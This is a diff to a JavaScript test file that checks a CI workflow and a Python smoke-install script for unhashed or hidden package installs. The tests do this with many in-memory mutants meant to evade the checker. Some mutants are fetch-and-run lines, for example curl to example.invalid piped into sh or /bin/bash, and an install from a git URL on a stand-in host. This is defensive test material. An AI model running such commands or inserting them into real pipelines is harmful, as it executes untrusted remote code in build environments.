+/** Applies one in-memory mutation; the text must contain the target (a stale mutant would pass silently). */
+function mutate(src, from, to, all = false) {
+  assert.ok(src.includes(from), `mutant target not found: ${from}`);
+  return all ? src.replaceAll(from, () => to) : src.replace(from, () => to); // function form: `$'` in `to` is data
+}
+
+test('AC-1.3: every installer line of ci.yml and smoke-install-py.sh is hashed from a committed lock or the project form', () => {
+  assert.deepEqual(ciProblems(text), []);
+  assert.deepEqual(smokeProblems(SMOKE_SH), []);
+  // The three former lines stay gone, by name.
+  const all = [...Object.values(jobs).flatMap(logicalOf), ...joinLogical(parseScript(SMOKE_SH).physical).filter((l) => !l.heredoc).map((l) => l.text)];
+  for (const former of ["pip install '.[sidecar]'", 'pip install -e .', "pip install '.[sidecar,dev]'", 'pip install --quiet --disable-pip-version-check "$target"']) {
+    assert.ok(!all.some((l) => l.includes(former)), `former line is back: ${former}`);
+  }
+  assert.ok(all.some((l) => l.includes('pip install') && l.includes(PROJECT_FORM)), 'the project form is used');
+});
+
+const GATE6_AUDIT = (lock) => `"$RUNNER_TEMP/audit-env/bin/pip-audit" --disable-pip --no-deps --progress-spinner off -r docker/${lock}`;
+/** Gate 6 assertions on logical lines (a continuation or quote cannot split a command across physical lines). */
+function assertGate6(jobsObj) {
+  const job = jobsObj.advisories;
+  // every script this test reads: no quote left open, no dead-code wrapper, no installer indirection
+  for (const step of stepsOf(job).filter((x) => typeof x.run === 'string')) {
+    assert.deepEqual(guardScript(step.run, { forbidControl: true }).problems, [], `gate 6 step: ${step.name}`);
+  }
+  lit(job, 'npm audit --audit-level=high');
+  lit(job, 'npm audit --prefix eval --audit-level=high');
+  const l = logicalOf(job);
+  assertLine(l, literal('"$RUNNER_TEMP/audit-env/bin/pip-audit" --path "$SITE" --progress-spinner off'));
+  assertLine(l, literal(GATE6_AUDIT('requirements-sidecar.lock')));
+  assertLine(l, literal(GATE6_AUDIT('requirements-build.lock')));
+  assertLine(l, /"\$RUNNER_TEMP\/audit-env\/bin\/python" -m pip install --require-hashes --only-binary=:all: -r ci\/locks\/pip-audit\.lock/);
+  assertLine(l, /"\$RUNNER_TEMP\/sidecar-env\/bin\/python" -m pip install --require-hashes --only-binary=:all: -r docker\/requirements-sidecar\.lock/);
+  assertLine(l, /"\$RUNNER_TEMP\/sidecar-env\/bin\/python" -m pip install --no-deps --no-index --no-build-isolation \./);
+  assert.ok(!l.some((x) => /pip-audit==/.test(x)), 'pip-audit comes from ci/locks/pip-audit.lock, not a bare specifier');
+}
+
+test('gate 6: npm audit (root + eval), pip-audit (installed env + both docker locks)', () => {
+  assertGate6(jobs);
+});
+
+test('AC-1.3 mutants (ci.yml, in memory): each makes the check fail', () => {
+  const P = '.venv/bin/python -m pip install';
+  const H = '--require-hashes --only-binary=:all: -r';
+  const DEV = `${P} ${H} ci/locks/dev-cp312.lock`;
+  const BUILD = `          ${P} ${H} docker/requirements-build.lock\n`;
+  const SIDE = '--progress-spinner off \\\n            -r docker/requirements-sidecar.lock';
+  const SIDE_ENV = '          "$RUNNER_TEMP/sidecar-env/bin/python" -m pip install --require-hashes --only-binary=:all: -r docker/requirements-sidecar.lock\n';
+  const G2_END = '          echo "INGUARD_PYTHON=$GITHUB_WORKSPACE/.venv/bin/python" >> "$GITHUB_ENV"\n      - run: npm ci --ignore-scripts';
+  const g2add = (line) => mutate(text, G2_END, G2_END.replace('\n      - run: npm ci', `\n          ${line}\n      - run: npm ci`));
+  const mutants = {
+    'bare pip install foo': mutate(text, DEV, `${P} foo`),
+    'former -e .': mutate(text, `${P} --no-deps --no-index --no-build-isolation -e .\n          echo "INGUARD_PYTHON`, `${P} -e .\n          echo "INGUARD_PYTHON`),
+    "former '.[sidecar,dev]'": mutate(text, `${P} --no-deps --no-index --no-build-isolation -e .\n          echo "INGUARD_PYTHON`, `${P} -e '.[sidecar,dev]'\n          echo "INGUARD_PYTHON`),
+    "former '.[sidecar]'": mutate(text, '-m pip install --no-deps --no-index --no-build-isolation .\n', "-m pip install '.[sidecar]'\n"),
+    'former pip-audit==': mutate(text, '"$RUNNER_TEMP/audit-env/bin/python" -m pip install ' + `${H} ci/locks/pip-audit.lock`, `"$RUNNER_TEMP/audit-env/bin/python" -m pip install 'pip-audit==2.10.1'`),
+    'lock path that does not exist': mutate(text, 'ci/locks/core-cp312.lock', 'ci/locks/core-cp399.lock'),
+    'matrix lock that does not exist': mutate(text, 'lock: cp314', 'lock: cp399', true),
+    'matrix lock unresolved': mutate(text, 'dev-${{ matrix.lock }}.lock', 'dev-${{ matrix.tag }}.lock', true),
+    'hashes dropped': mutate(text, DEV, `${P} -r ci/locks/dev-cp312.lock`),
+    '--only-binary dropped': mutate(text, DEV, `${P} --require-hashes -r ci/locks/dev-cp312.lock`),
+    'requirements file that is not a lock': mutate(text, DEV, `${P} ${H} pyproject.toml`),
+    'project form missing --no-index': mutate(text, '--no-deps --no-index --no-build-isolation -e .', '--no-deps --no-build-isolation -e .', true),
+    'trailing comment hides a bare install': mutate(text, DEV, `${P} foo # ${H} ci/locks/dev-cp312.lock`),
+    'build lock removed before the project install': mutate(text, BUILD, ''),
+    'build lock only in a comment': mutate(text, BUILD, `          # ${P} ${H} docker/requirements-build.lock\n`),
+    'pip lock removed': mutate(text, `          ${P} ${H} scripts/requirements-pip.lock\n`, ''),
+    'bare install inside a heredoc': mutate(text, '          npm run build\n', `          npm run build\n          cat <<'EOT'\n          ${P} foo\n          EOT\n`),
+    // E5: `-m pip \` + `install foo`
+    'E5 pip install split across a continuation': mutate(text, DEV, `${P.replace(' install', '')} \\\n          install foo`),
+    // E3: an indented terminator does not end a heredoc, so the real lock line after it is data
+    'E3 indented heredoc terminator': mutate(text, BUILD, `          cat <<'EOT'\n          x\n            EOT\n${BUILD}`),
+    // E4: `<<\EOT` is a heredoc; the lock line inside it never runs
+    'E4 backslash heredoc delimiter': mutate(text, BUILD, `          cat <<\\EOT\n${BUILD}          EOT\n`),
+    'heredoc with a partly quoted delimiter': mutate(text, BUILD, `          cat <<E"O"T\n${BUILD}          EOT\n`),
+    // E6: a matrix value runs as the script
+    'E6 matrix value is the installer': mutate(mutate(text, 'lock: cp312', 'lock: cp312\n            setup: .venv/bin/python -m pip install foo'), '        run: .venv/bin/python -m pytest -q', '        run: ${{ matrix.setup }}'),
+    // E7: job env + eval
+    'E7 job env + eval': mutate(mutate(text, '    name: gate 2 - typescript (node ${{ matrix.node }})\n', '    name: gate 2 - typescript (node ${{ matrix.node }})\n    env:\n      SETUP: .venv/bin/python -m pip install foo\n'), '        run: npm test\n', '        run: eval "$SETUP"\n'),
+    'workflow env installer': mutate(text, "  CI: 'true'\n", "  CI: 'true'\n  SETUP: .venv/bin/python -m pip install foo\n"),
+    'eval outside gate 7': mutate(text, '        run: npm test\n', '        run: eval "echo hi"\n'),
+    'sh -c outside gate 7': mutate(text, '        run: npm test\n', "        run: bash -c 'npm test'\n"),
+    // m1
+    'E9 pip download': mutate(text, DEV, `${P.replace('install', 'download')} foo`),
+    'E10 pip wheel': mutate(text, DEV, `${P.replace('install', 'wheel')} foo`),
+    'E11 pipx run': mutate(text, DEV, 'pipx run foo'),
+    'E11 uvx': mutate(text, DEV, 'uvx foo'),
+    'E21 setup-python pip-version': mutate(text, "python-version: '3.12'\n", "python-version: '3.12'\n          pip-version: '25.0'\n"),
+    // round 2: the installer is found by command word, not by spelling
+    'N1 -mpip': g2add('.venv/bin/python -mpip install foo'),
+    'N2 -m quoted pip': g2add(".venv/bin/python -m 'pip' install foo"),
+    'N3 quoted venv pip script': mutate(text, `          "$RUNNER_TEMP/audit-env/bin/python" -m pip install ${H} ci/locks/pip-audit.lock\n`, `          "$RUNNER_TEMP/audit-env/bin/python" -m pip install ${H} ci/locks/pip-audit.lock\n          "$RUNNER_TEMP/audit-env/bin/pip" install foo\n`),
+    'N4 pip script download': g2add('.venv/bin/pip download foo -d "$RUNNER_TEMP/w"'),
+    'N5 venv --upgrade-deps': mutate(text, '          python -m venv "$RUNNER_TEMP/audit-env"\n', '          python -m venv --upgrade-deps "$RUNNER_TEMP/audit-env"\n'),
+    'N9 matrix expression as the module': mutate(mutate(text, 'lock: cp312', 'lock: cp312\n            tool: pip'), '          npm run build\n      - name: pytest', '          npm run build\n          .venv/bin/python -m ${{ matrix.tool }} install foo\n      - name: pytest'),
+    'N9b matrix.python as a whole word': g2add('${{ matrix.python }} foo'),
+    'N6 lock line in if false': mutate(text, SIDE_ENV, `          if false; then\n${SIDE_ENV}          fi\n`),
+    'N13 lock line in an uncalled function': mutate(text, SIDE_ENV, `          unused() {\n${SIDE_ENV}          }\n`),
+    'N6b return in an install step': g2add('return 0'),
+    'N6c exec in an install step': g2add('exec true'),
+    'N8b fake heredoc in a trailing comment hides eval': mutate(text, '        run: npm test\n', '        run: |\n          npm test # <<true\n          eval "$SETUP"\n          true\n'),
+    'N8c eval (control)': mutate(text, '        run: npm test\n', '        run: |\n          npm test\n          eval "$SETUP"\n'),
+    'N11 <<$\'EOT\' heredoc hides the sidecar lock': mutate(text, SIDE_ENV, `          cat > /dev/null <<$'EOT'\n${SIDE_ENV}          EOT\n`),
+    'N12 ANSI-C string spans lines': mutate(text, SIDE_ENV, `          : $'\\'\n${SIDE_ENV}          \\''\\'\n`),
+    'N14 piped into bash': mutate(text, '        run: npm test\n', `        run: printf '%s\\n' "$SETUP" | bash\n`),
+    'N14b piped into sh': mutate(text, '        run: npm test\n', '        run: curl -fsS https://example.invalid/x | sh\n'),
+    'N14c piped into an absolute-path shell': mutate(text, '        run: npm test\n', '        run: curl -fsS https://example.invalid/x | /bin/bash -s\n'),
+  };
+  for (const [name, mutated] of Object.entries(mutants)) {
+    assert.ok(ciProblems(mutated).length > 0, `mutant must fail the check: ${name}`);
+  }
+  // A mutant is detected for the intended reason, not an unrelated one.
+  assert.match(ciProblems(mutants['lock path that does not exist']).join('\n'), /not a committed lock \(ci\/locks\/core-cp399\.lock\)/);
+  assert.match(ciProblems(mutants['build lock only in a comment']).join('\n'), /project install before its pip lock, env lock and docker\/requirements-build\.lock/);
+  assert.match(ciProblems(mutants['E5 pip install split across a continuation']).join('\n'), /backslash continuation/);
+  assert.match(ciProblems(mutants['E3 indented heredoc terminator']).join('\n'), /inside a heredoc|unterminated heredoc/);
+  assert.match(ciProblems(mutants['E4 backslash heredoc delimiter']).join('\n'), /inside a heredoc/);
+  assert.match(ciProblems(mutants['E6 matrix value is the installer']).join('\n'), /outside a step run script/);
+  assert.match(ciProblems(mutants['E7 job env + eval']).join('\n'), /outside a step run script|eval/);
+  assert.match(ciProblems(mutants['E21 setup-python pip-version']).join('\n'), /pip-version/);
+  for (const [k, re] of Object.entries({
+    'N1 -mpip': /unrecognised installer line/, 'N2 -m quoted pip': /unrecognised installer line/, 'N3 quoted venv pip script': /unrecognised installer line/, 'N4 pip script download': /unrecognised installer line/,
+    'N5 venv --upgrade-deps': /python -m venv with an option/, 'N9 matrix expression as the module': /outside a step run script|expression/, 'N9b matrix.python as a whole word': /expression/,
+    'N6 lock line in if false': /control flow/, 'N13 lock line in an uncalled function': /control flow/, 'N6b return in an install step': /control flow/, 'N6c exec in an install step': /control flow/,
+    'N8b fake heredoc in a trailing comment hides eval': /eval/, 'N8c eval (control)': /eval/, 'N11 <<$\'EOT\' heredoc hides the sidecar lock': /inside a heredoc|before/, 'N12 ANSI-C string spans lines': /quote stays open/,
+    'N14 piped into bash': /hides commands/, 'N14b piped into sh': /hides commands/, 'N14c piped into an absolute-path shell': /hides commands/,
+  })) assert.match(ciProblems(mutants[k]).join('\n'), re, k);
+  // labels are not executed: a step name may say `uv` or `pip install` (F5); a future hash-locked tool job passes (F1)
+  assert.deepEqual(ciProblems(mutate(text, '      - name: Isolated wheel + sdist install smoke', '      - name: uv and pip install in prose\n        env: { X: y }\n        run: true\n      - name: Isolated wheel + sdist install smoke')).filter((x) => /outside a step run/.test(x)), []);
+  const TOOL_JOB = `
+  tool-scan:
+    name: gate 9 - tool (uv in a name)
+    runs-on: ubuntu-24.04
+    timeout-minutes: 20
+    steps:
+      - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7.0.1
+        with:
+          persist-credentials: false
+      - name: Install checkov from the hash lock
+        run: |
+          python -m venv "$RUNNER_TEMP/checkov-env"
+          "$RUNNER_TEMP/checkov-env/bin/python" -m pip install ${H} scripts/requirements-pip.lock
+          "$RUNNER_TEMP/checkov-env/bin/python" -m pip install ${H} ci/locks/checkov.lock
+      - name: checkov
+        run: |
+          "$RUNNER_TEMP/checkov-env/bin/checkov" -f docker/sidecar.Dockerfile \\
+            --framework dockerfile --compact --quiet
+`;
+  assert.deepEqual(ciProblems(`${text.trimEnd()}\n${TOOL_JOB}`), []);
+  // future jobs without Python installs (npm SBOM, Trivy image SBOM through repo scripts) stay clean (F2, F3)
+  const SBOM_JOB = `
+  sbom-npm:
+    name: gate 11 - npm SBOM (CycloneDX)
+    runs-on: ubuntu-24.04
+    timeout-minutes: 15
+    steps:
+      - run: npm ci --ignore-scripts
+      - run: npm sbom --sbom-format cyclonedx --omit=dev > sbom-npm.cdx.json
+      - run: jq -e '.bomFormat == "CycloneDX" and (.components | length) > 0' sbom-npm.cdx.json
+      - name: Trivy image SBOM
+        run: |
+          bash scripts/install-trivy.sh "$RUNNER_TEMP/bin"
+          docker save inguard-sidecar:ci -o "$RUNNER_TEMP/sidecar.tar"
+          "$RUNNER_TEMP/bin/trivy" image --input "$RUNNER_TEMP/sidecar.tar" --format cyclonedx --output "$RUNNER_TEMP/sbom-image.cdx.json" --scanners license
+`;
+  assert.deepEqual(ciProblems(`${text.trimEnd()}\n${SBOM_JOB}`), []);
+
+  // E1 / E2 change a pip-audit line, which is no installer call: gate 6 must catch them on logical lines.
+  const AUDIT_SIDE = '          "$RUNNER_TEMP/audit-env/bin/pip-audit" --disable-pip --no-deps --progress-spinner off \\\n            -r docker/requirements-sidecar.lock\n';
+  const gate6 = {
+    'N7 audit lock inside a multi-line quote': mutate(text, AUDIT_SIDE, `          : '\n${AUDIT_SIDE}          '\n`),
+    'N6d audit lock in if false': mutate(text, AUDIT_SIDE, `          if false; then\n${AUDIT_SIDE}          fi\n`),
+    'E1 echo continuation before the sidecar -r line': mutate(text, SIDE, '--progress-spinner off \\\n            echo \\\n            -r docker/requirements-sidecar.lock'),
+    'E2 the audit line wrapped in a multi-line quote': mutate(text, '          "$RUNNER_TEMP/audit-env/bin/pip-audit" --disable-pip --no-deps --progress-spinner off \\\n            -r docker/requirements-sidecar.lock', "          : '\"$RUNNER_TEMP/audit-env/bin/pip-audit\" --disable-pip --no-deps --progress-spinner off \\\n            -r docker/requirements-sidecar.lock'"),
+  };
+  for (const [name, mutated] of Object.entries(gate6)) {
+    const parsed = YAML.parse(mutated).jobs; // a YAML error must not count as the mutant failing
+    assert.throws(() => assertGate6(parsed), /missing whole line|gate 6 step/, `gate 6 must fail: ${name}`);
+  }
+});
+
+test('AC-1.3 mutants (smoke-install-py.sh, in memory): each makes the check fail', () => {
+  const V = '"$venv/bin/python" -m pip install --quiet';
+  const INST = `${V} --no-deps --no-index --no-build-isolation "$target"`;
+  const BUILDLINE = `  ${V} --require-hashes --only-binary=:all: -r "$BUILD_LOCK"\n`;
+  const META = '"$PY" -I "$REPO_ROOT/scripts/check_wheel_metadata.py" "$WHEEL" "$REPO_ROOT/pyproject.toml" || fail "wheel Requires-Dist differs from pyproject.toml"\n';
+  const mutants = {
+    'former "$target" install': mutate(SMOKE_SH, INST, `${V} --disable-pip-version-check "$target"`),
+    'bare pip install foo': mutate(SMOKE_SH, INST, `${V} foo`),
+    'lock path that does not exist': mutate(SMOKE_SH, 'ci/locks/core-$PYTAG.lock', 'ci/locks/core-x-$PYTAG.lock'),
+    'lock variable unresolved': mutate(SMOKE_SH, '-r "$env_lock"', '-r "$NO_SUCH_LOCK"'),
+    'lock variable not a lock': mutate(SMOKE_SH, 'CORE_LOCK="$REPO_ROOT/ci/locks/core-$PYTAG.lock"', 'CORE_LOCK="$REPO_ROOT/pyproject.toml"'),
+    'hashes dropped': mutate(SMOKE_SH, `${V} --require-hashes --only-binary=:all: -r "$env_lock"`, `${V} -r "$env_lock"`),
+    'build lock removed before the project install': mutate(SMOKE_SH, BUILDLINE, ''),
+    'build lock only in a comment': mutate(SMOKE_SH, BUILDLINE, `  # ${BUILDLINE.trim()}\n`),
+    'bare install inside the smoke.py heredoc': mutate(SMOKE_SH, 'import importlib\n', 'import importlib\n"$venv/bin/python" -m pip install foo\n'),
+    'E15 pip install split across a continuation': mutate(SMOKE_SH, INST, '"$venv/bin/python" -m pip \\\n    install foo'),
+    'E12 run_venv target is a URL': mutate(SMOKE_SH, 'run_venv wheel-base "$WHEEL" base', 'run_venv wheel-base "git+https://example.invalid/x.git" base'),
+    'E13 literal env-lock argument': mutate(SMOKE_SH, 'run_venv sdist "$SDIST" base "$CORE_LOCK"', 'run_venv sdist "$SDIST" base "$WORK/anything.txt"'),
+    'E14 CORE_LOCK reassigned later': mutate(SMOKE_SH, 'run_venv wheel-base', 'CORE_LOCK="$REPO_ROOT/docker/requirements-build.lock"\nrun_venv wheel-base'),
+    'E16 metadata check deleted': mutate(SMOKE_SH, META, ''),
+    'E16 metadata check only in a comment': mutate(SMOKE_SH, META, `# ${META}`),
+    'E17 run_venv wheel-sidecar deleted': mutate(SMOKE_SH, 'run_venv wheel-sidecar "${WHEEL}[sidecar]" sidecar "$SIDECAR_LOCK"\n', ''),
+    'E18 run_venv sdist deleted': mutate(SMOKE_SH, 'run_venv sdist "$SDIST" base "$CORE_LOCK"\n', ''),
+    'E19 exit 0 after strict mode': mutate(SMOKE_SH, 'set -euo pipefail\n', 'set -euo pipefail\nexit 0\n'),
+    'E20 skipped unless CI': mutate(SMOKE_SH, 'set -euo pipefail\n', 'set -euo pipefail\n[ -z "${CI:-}" ] || exit 0\n'),
+    'smoke run swallowed': mutate(SMOKE_SH, '|| fail "$label smoke failed"', '|| true'),
+    'eval in the smoke': mutate(SMOKE_SH, 'set -euo pipefail\n', 'set -euo pipefail\neval "$X"\n'),
+    'S1 venv pip script': mutate(SMOKE_SH, BUILDLINE, `${BUILDLINE}  "$venv/bin/pip" install --quiet foo\n`),
+    'S2 fail() redefined': mutate(SMOKE_SH, 'run_venv wheel-base', 'fail() { echo "$*" >&2; }\nrun_venv wheel-base'),
+    'S3 run_venv() redefined': mutate(SMOKE_SH, 'run_venv wheel-base', 'run_venv() { log "skip $1"; }\nrun_venv wheel-base'),
+    'S4 return 0 first in run_venv': mutate(SMOKE_SH, 'local label="$1" target="$2" mode="$3" env_lock="$4"\n', 'local label="$1" target="$2" mode="$3" env_lock="$4"\n  return 0\n'),
+    'S5 if false around the calls': mutate(mutate(SMOKE_SH, 'run_venv wheel-base', 'if false; then\nrun_venv wheel-base'), 'run_venv sdist "$SDIST" base "$CORE_LOCK"\n', 'run_venv sdist "$SDIST" base "$CORE_LOCK"\nfi\n'),
+    'S6 fake heredoc in a trailing comment hides exit 0': mutate(SMOKE_SH, 'set -euo pipefail\n', 'set -euo pipefail\n: # <<true\nexit 0\ntrue\n'),
+    'S7 exec true': mutate(SMOKE_SH, 'set -euo pipefail\n', 'set -euo pipefail\nexec true\n'),
+    'S8 skip keyed on RUNNER_TEMP': mutate(SMOKE_SH, 'set -euo pipefail\n', 'set -euo pipefail\n[ -z "${RUNNER_TEMP:-}" ] || exec true\n'),
+    'S8b skip keyed on RUNNER_TEMP with return-free exit': mutate(SMOKE_SH, 'set -euo pipefail\n', 'set -euo pipefail\n[ -z "${RUNNER_TEMP:-}" ] && log skip\n'),
+    'S9 REPO_ROOT reassigned': mutate(SMOKE_SH, 'PIP_LOCK="$REPO_ROOT/scripts/requirements-pip.lock"\n', 'REPO_ROOT="$WORK/r"\nPIP_LOCK="$REPO_ROOT/scripts/requirements-pip.lock"\n'),
+    'S10 set +o errexit': mutate(SMOKE_SH, 'set -euo pipefail\n', 'set -euo pipefail\nset +o errexit\n'),
+    'S10b set +eu': mutate(SMOKE_SH, 'set -euo pipefail\n', 'set -euo pipefail\nset +eu\n'),
+    'S11 <<$\'EOT\' heredoc hides the build lock': mutate(SMOKE_SH, BUILDLINE, `  cat > /dev/null <<$'EOT'\n${BUILDLINE}EOT\n`),
+    'S12 ANSI-C string spans lines': mutate(SMOKE_SH, BUILDLINE, `  : $'\\'\n${BUILDLINE}  \\''\\'\n`),
+    'S13 piped into bash': mutate(SMOKE_SH, 'set -euo pipefail\n', 'set -euo pipefail\necho x | bash\n'),
+    'S14 PATH reassigned': mutate(SMOKE_SH, 'set -euo pipefail\n', 'set -euo pipefail\nPATH=/nonexistent\n'),
+    'S15 venv --upgrade-deps': mutate(SMOKE_SH, '"$PY" -m venv "$venv"', '"$PY" -m venv --upgrade-deps "$venv"'),
+  };
+  for (const [name, mutated] of Object.entries(mutants)) {
+    assert.ok(smokeProblems(mutated).length > 0, `mutant must fail the check: ${name}`);
+  }
+  assert.match(smokeProblems(mutants['bare install inside the smoke.py heredoc']).join('\n'), /inside a heredoc/);
+  assert.match(smokeProblems(mutants['build lock only in a comment']).join('\n'), /project install before its pip lock, env lock and docker\/requirements-build\.lock/);
+  assert.match(smokeProblems(mutants['lock path that does not exist']).join('\n'), /core-x-cp312\.lock/);
+  assert.match(smokeProblems(mutants['E15 pip install split across a continuation']).join('\n'), /backslash continuation/);
+  assert.match(smokeProblems(mutants['E19 exit 0 after strict mode']).join('\n'), /exit without a non-zero literal status/);
+  assert.match(smokeProblems(mutants['E20 skipped unless CI']).join('\n'), /keyed on CI/);
+  for (const [k, re] of Object.entries({
+    'S2 fail() redefined': /function fail/, 'S3 run_venv() redefined': /function run_venv/, 'S4 return 0 first in run_venv': /function run_venv differs|forbidden command return/,
+    'S5 if false around the calls': /inside control flow/, 'S6 fake heredoc in a trailing comment hides exit 0': /exit without a non-zero literal/, 'S7 exec true': /forbidden command exec/,
+    'S8 skip keyed on RUNNER_TEMP': /forbidden command exec/, 'S9 REPO_ROOT reassigned': /assignment to a lock/, 'S10 set +o errexit': /set outside the pinned lines/,
+    'S10b set +eu': /set outside the pinned lines/, 'S11 <<$\'EOT\' heredoc hides the build lock': /inside a heredoc|project install before/, 'S12 ANSI-C string spans lines': /quote stays open/,
+    'S15 venv --upgrade-deps': /python -m venv with an option/, 'S1 venv pip script': /unrecognised installer line/, 'S14 PATH reassigned': /assignment to a lock/,
+  })) assert.match(smokeProblems(mutants[k]).join('\n'), re, k);
+  assert.match(smokeProblems(mutants['E14 CORE_LOCK reassigned later']).join('\n'), /assignment to a lock/);
+});
+
+test('AC-1.3: the CI-only Python smoke stays wired into gate 3 (a mutation that drops the step fails)', () => {
+  assertSmokeWired(jobs.python);
+  const dropped = YAML.parse(mutate(text, 'run: bash scripts/smoke-install-py.sh', 'run: echo skipped')).jobs.python;
+  assert.throws(() => assertSmokeWired(dropped));
+  const renamed = YAML.parse(mutate(text, 'PYTHON: ${{ github.workspace }}/.venv/bin/python', 'PYTHON: python3')).jobs.python;
+  assert.throws(() => assertSmokeWired(renamed));
+});
+
+test('AC-1.2: lock per job (ARCHITECTURE 10.2); the unicode job installs nothing', () => {
+  const envLocks = (job) => {
+    const resolve = ciResolver(job);
+    const out = new Set();
+    for (const { text: l, heredoc } of jobLogicalMarked(job)) {
+      const m = heredoc ? null : /-m pip install --require-hashes --only-binary=:all: -r (.+)$/.exec(l.replace(/\$\{\{\s*([^}]*?)\s*\}\}/g, '${{$1}}'));
+      for (const p of m ? (resolve(m[1]) ?? []) : []) if (p !== PIP_LOCK_PATH && p !== BUILD_LOCK_PATH) out.add(p);
+    }
+    return [...out].sort();
+  };
+  const dev312 = ['ci/locks/dev-cp312.lock'];
+  const expected = {
+    typescript: dev312,
+    python: ['ci/locks/dev-cp312.lock', 'ci/locks/dev-cp314.lock'],
+    'lint-rules': ['ci/locks/core-cp312.lock'],
+    parity: ['ci/locks/dev-cp312.lock', 'ci/locks/dev-cp314.lock'],
+    advisories: ['ci/locks/pip-audit.lock', 'docker/requirements-sidecar.lock'],
+    container: dev312,
+    unicode: [],
+    'schemas-assets': [],
+    'offline-eval': [],
+  };
+  for (const [name, locks] of Object.entries(expected)) assert.deepEqual(envLocks(jobs[name]), locks, name);
+  for (const name of ['python', 'parity']) {
+    const m = jobs[name].strategy.matrix;
+    for (const py of m.python.map(String)) {
+      const inc = m.include.filter((i) => String(i.python) === py);
+      assert.deepEqual(inc.map((i) => i.lock), [`cp${py.replace('.', '')}`], `${name}: lock tag of python ${py}`);
+    }
+  }
+  assert.ok(!jobLogicalMarked(jobs.unicode).some((l) => callsInstaller(l.text)), 'the unicode job installs nothing');
+});
+
 test('no invisible / bidi / format characters in files owned by this task', () => {
   const RAW = /[\p{Cf}\p{Zl}\p{Zp}\u180e]/u; // Cf covers soft hyphen, ZW*, bidi controls, BOM, tags
-  for (const rel of ['.github/workflows/ci.yml', 'scripts/smoke-install-ts.sh', 'scripts/smoke-install-py.sh', 'scripts/.AGENTS.md', 'README.md', 'ts/test/ci-workflow.test.mjs', 'ts/test/.AGENTS.md']) {
+  for (const rel of ['.github/workflows/ci.yml', 'scripts/smoke-install-ts.sh', 'scripts/smoke-install-py.sh', 'scripts/check_wheel_metadata.py', 'python/tests/test_wheel_metadata.py', 'scripts/.AGENTS.md', 'README.md', 'ts/test/ci-workflow.test.mjs', 'ts/test/.AGENTS.md']) {
     const p = path.join(REPO, rel);
     if (!fs.existsSync(p)) continue;
     const m = RAW.exec(fs.readFileSync(p, 'utf8'));
